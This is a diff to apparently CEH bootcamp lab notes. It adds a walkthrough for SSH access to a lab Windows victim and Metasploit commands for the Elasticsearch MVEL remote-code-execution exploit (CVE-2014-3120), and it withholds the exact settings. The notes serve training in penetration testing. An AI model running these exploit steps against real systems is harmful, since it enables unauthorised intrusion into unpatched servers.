@@ -166,7 +166,36 @@ https://github.com/deanbushmiller/CEH-bootcamp/blob/master/4Day/The_Easiest_Meta
 
 
 ### 06
-* As a replacement free courses
+
+### Exploit
+* We have SSH credentials so we can do anything. But we are not.
+* Start a SSH instance and escalate priv.
+* IN KALI
+* 	@ root
+* 		ssh 10.0.0.21 -l boba_fett
+* 	Supply password from your Artifact's sheet
+* 		CTRL Z
+* You now have a remote shell on the windows victim ( it will NOT act like your Kali terminal)
+* What you can do depends on administrator skills.
+* 	
+* Exploit port 9200
+* IN KALI
+* 	@ msf6>
+* 	? what services have we captured
+* 		services
+* 	? use exploit (CVE-2014-3120)
+* I am not giving you the settings for set ( you must think and apply what you have learned)
+* 		use exploit/multi/elasticsearch/script_mvel_rce
+* 		set RHOST
+* 		set LHOST
+* 		set RPORT
+* 		set LPORT 4444
+* normally we set PAYLOAD but we are trying to verify exploit only
+* 		run
+* returned message: Exploit completed, but no session was created.
+
+
+#### As a replacement free courses
 * https://www.tutorialspoint.com/metasploit/index.htm
 * https://www.offensive-security.com/metasploit-unleashed/
 * If you have vmware or virtualbox / you need space & RAM
